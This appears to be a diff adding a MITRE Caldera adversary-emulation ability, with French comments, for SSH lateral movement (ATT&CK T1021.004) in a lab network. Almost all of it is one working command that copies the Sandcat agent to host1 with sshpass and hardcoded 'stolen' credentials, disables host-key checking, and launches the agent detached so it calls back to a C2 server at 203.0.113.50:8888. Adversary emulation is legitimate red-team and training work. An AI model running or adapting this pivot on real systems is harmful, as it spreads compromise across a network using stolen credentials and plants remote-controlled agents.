@@ -1,0 +1,20 @@
+# Capacité Caldera — Mouvement latéral par SSH (ATT&CK T1021.004).
+# Depuis la victime host4, l'attaquant pivote vers un autre poste du réseau
+# entreprise (host1, 10.0.10.10) avec des identifiants « volés » (labuser) :
+#   1. transfert du binaire Sandcat via scp (T1570 Lateral Tool Transfer) ;
+#   2. lancement de l'agent détaché (setsid/nohup) sur la cible.
+# => un SECOND agent Sandcat s'enregistre auprès du C2 : la compromission se
+#    propage et la collecte/exfiltration peut être relancée depuis host1.
+# NB : commande sur UNE seule ligne (Caldera supprime les sauts de ligne).
+- id: 5bc3c91e-b2db-4df9-a4cc-0caddab9feb5
+  name: Mouvement latéral SSH vers host1
+  description: Pivot SSH vers host1 avec des identifiants volés, transfert et lancement d'un second agent Sandcat.
+  tactic: lateral-movement
+  technique:
+    attack_id: T1021.004
+    name: "Remote Services: SSH"
+  platforms:
+    linux:
+      sh:
+        command: |-
+          sshpass -p 'labpass' scp -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 /tmp/sandcat labuser@10.0.10.10:/tmp/sandcat 2>&1 && sshpass -p 'labpass' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 labuser@10.0.10.10 'chmod +x /tmp/sandcat && setsid nohup /tmp/sandcat -server http://203.0.113.50:8888 -group red > /tmp/sandcat.log 2>&1 & sleep 3; echo "pivot ok : second agent Sandcat lance sur $(hostname)"' 2>&1 || echo "mouvement lateral : echec du pivot SSH/scp"
